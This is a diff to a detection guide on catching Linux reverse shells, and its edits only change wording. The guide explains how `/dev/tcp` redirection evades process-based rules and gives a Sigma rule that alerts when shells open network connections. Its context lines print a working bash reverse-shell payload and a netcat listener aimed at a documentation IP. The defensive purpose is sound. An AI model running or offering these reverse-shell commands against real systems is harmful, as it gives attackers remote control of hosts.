@@ -13,7 +13,7 @@ attack: ["T1059.004", "T1059.006"]
 
 ## Shell redirection leaves no process
 
-A web shell or a command injection bug gives an attacker one command at a time, so the first thing they run is a reverse shell back to a listener such as `nc -lvnp 443` on 203.0.113.10. The classic payload is `bash -i >& /dev/tcp/203.0.113.10/443 0>&1`, and `/dev/tcp` is not a file at all. Bash itself opens the socket when it sees that path in a redirection, which means bash starts no process with `/dev/tcp` in its arguments when someone types the line into an interactive shell.
+A web shell or a command injection bug gives an attacker one command at a time, so the first thing they run is a reverse shell back to a listener such as `nc -lvnp 443` on 203.0.113.10. The classic payload is `bash -i >& /dev/tcp/203.0.113.10/443 0>&1`, and `/dev/tcp` isn't a file at all. Bash itself opens the socket when it sees that path in a redirection, which means bash starts no process with `/dev/tcp` in its arguments when someone types the line into an interactive shell.
 
 The process rule only sees the payload when something wraps it, which most exploits do. A web shell runs `sh -c "bash -c 'bash -i >& /dev/tcp/...'"`, a cron entry runs it through `/bin/sh -c`, and that wrapper's command line is what Sysmon for Linux, auditd `execve` and Elastic Defend record. The network rule further down catches the unwrapped case, so deploy the two together.
 
@@ -155,7 +155,7 @@ The OpenBSD netcat that Ubuntu ships has no `-e`, so attackers on Ubuntu pipe a 
 
 ## Shells that open sockets
 
-SigmaHQ's [Linux Reverse Shell Indicator](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/network_connection/net_connection_lnx_back_connect_shell_dev.yml) takes the other approach and alerts when bash opens any connection that is not to localhost. It needs no knowledge of the payload, so typed redirections, encoded payloads and future variants all match. The rule below adds `ksh`, which supports `/dev/tcp` as well, and `zsh`, whose `ztcp` module opens sockets. `dash`, the `/bin/sh` on Debian and Ubuntu, has no `/dev/tcp`, so it can stay out.
+SigmaHQ's [Linux Reverse Shell Indicator](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/network_connection/net_connection_lnx_back_connect_shell_dev.yml) takes the other approach and alerts when bash opens any connection that isn't to localhost. It needs no knowledge of the payload, so typed redirections, encoded payloads and future variants all match. The rule below adds `ksh`, which supports `/dev/tcp` as well, and `zsh`, whose `ztcp` module opens sockets. `dash`, the `/bin/sh` on Debian and Ubuntu, has no `/dev/tcp`, so it can stay out.
 
 ```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="7-15"
 title: Shell opened a network connection
@@ -200,7 +200,7 @@ filter:
   condition: not selection
 ```
 
-The filter names one destination and one port, so an attacker who gets into the same container and calls home still alerts. Do not filter the health checks by command line here, because a network event carries no command line in Sysmon for Linux, and matching on the process name alone would hide every reverse shell on the host.
+The filter names one destination and one port, so an attacker who gets into the same container and calls home still alerts. You shouldn't filter the health checks by command line here, as a network event carries no command line in Sysmon for Linux, and matching on the process name alone would hide every reverse shell on the host.
 
 ## Severity and tuning
 
